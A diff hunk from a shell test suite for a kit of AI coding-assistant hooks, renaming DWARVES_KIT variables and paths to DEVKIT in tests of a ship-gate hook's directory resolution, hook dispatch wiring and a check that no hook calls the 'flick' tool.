+# 6b: payload has no .cwd, so the anchor's DEVKIT_INVOCATION_CWD carries it
 AN_RAW=$( cd "$AN_PARENT/session-repo/sub" \
   && printf '{"tool_input":{"command":"cd ../../other-repo && git push origin feat/x"}}' \
-  | env -u DWARVES_KIT_INVOCATION_CWD DWARVES_KIT_PRINT_CDDIR=1 bash "$ANCHOR" "$KIT_DIR/hooks/ship-gate.sh" 2>/dev/null )
-_cddir_check "anchor: ship-gate relative cd resolves via DWARVES_KIT_INVOCATION_CWD (6b)" "$AN_RAW"
+  | env -u DEVKIT_INVOCATION_CWD DEVKIT_PRINT_CDDIR=1 bash "$ANCHOR" "$KIT_DIR/hooks/ship-gate.sh" 2>/dev/null )
+_cddir_check "anchor: ship-gate relative cd resolves via DEVKIT_INVOCATION_CWD (6b)" "$AN_RAW"
 # 6c: no embedded cd, so ROOT comes from git -C "$REAL_CWD". The BACKLOG advisory fires
 # only when ROOT is other-repo (the payload's repo), never the anchored session-repo.
 ( cd "$AN_PARENT/other-repo" && git checkout -q -b feat/anchor-probe && mkdir -p _meta \
@@ -2855,7 +2855,7 @@ while IFS= read -r _cmd; do
   case "$_rc" in 126|127) AN_BAD="$AN_BAD [$_rc] $_cmd" ;; esac
 done <<EOF
 $(jq -r '.hooks[][].hooks[].command' "$KIT_DIR/hooks/hooks.json" | sed 's|${CLAUDE_PLUGIN_ROOT}|'"$KIT_DIR"'|g')
-$(jq -r '.hooks[][].hooks[].command' "$KIT_DIR/settings.json" | sed 's|$HOME/.claude/dwarves-kit|'"$KIT_DIR"'|g')
+$(jq -r '.hooks[][].hooks[].command' "$KIT_DIR/settings.json" | sed 's|$HOME/.claude/devkit|'"$KIT_DIR"'|g')
 EOF
 assert_true "anchor: smoke exec, all $AN_N dispatch entries launch (no 126/127)${AN_BAD:+:$AN_BAD}" "$([ "$AN_N" -gt 0 ] && [ -z "$AN_BAD" ] && echo 0 || echo 1)"
 
@@ -2875,7 +2875,7 @@ _wired() {  # _wired <hook basename> <hooks.json|settings.json> : that entry's c
       | sed 's|${CLAUDE_PLUGIN_ROOT}|'"$KIT_DIR"'|g'
   else
     jq -r '.hooks[][].hooks[].command' "$KIT_DIR/settings.json" | grep -m1 "/hooks/$1\"\{0,1\}\$" \
-      | sed 's|$HOME/.claude/dwarves-kit|'"$KIT_DIR"'|g'
+      | sed 's|$HOME/.claude/devkit|'"$KIT_DIR"'|g'
   fi
 }
 _gate_rc() {  # _gate_rc <cwd> <payload> <hook> <table> [env assignments...] : exit code of the wired run
@@ -2978,7 +2978,7 @@ echo "=== flick: a command-layer tool, never called from a hook (no LLM API call
 # ============================================================
 FLICK_HITS="$(grep -rIl -e 'bin/flick' -e 'lib/decide' -e 'flick\.sh' "$KIT_DIR/hooks" 2>/dev/null | grep -v '/tests/' || true)"
 assert_true "no file under hooks/ references flick" "$([ -z "$FLICK_HITS" ] && echo 0 || echo 1)"
-FLICK_PLANT="$(mktemp -d "${TMPDIR:-/tmp}/kit.XXXXXX")" || exit 1; echo 'bash "$DWARVES_KIT/bin/flick" < x' > "$FLICK_PLANT/h.sh"
+FLICK_PLANT="$(mktemp -d "${TMPDIR:-/tmp}/kit.XXXXXX")" || exit 1; echo 'bash "$DEVKIT/bin/flick" < x' > "$FLICK_PLANT/h.sh"
 assert_true "the flick pin is not vacuous: a planted reference is found" "$(grep -rIl -e 'bin/flick' "$FLICK_PLANT" >/dev/null 2>&1 && echo 0 || echo 1)"
 rm -r "$FLICK_PLANT"
 
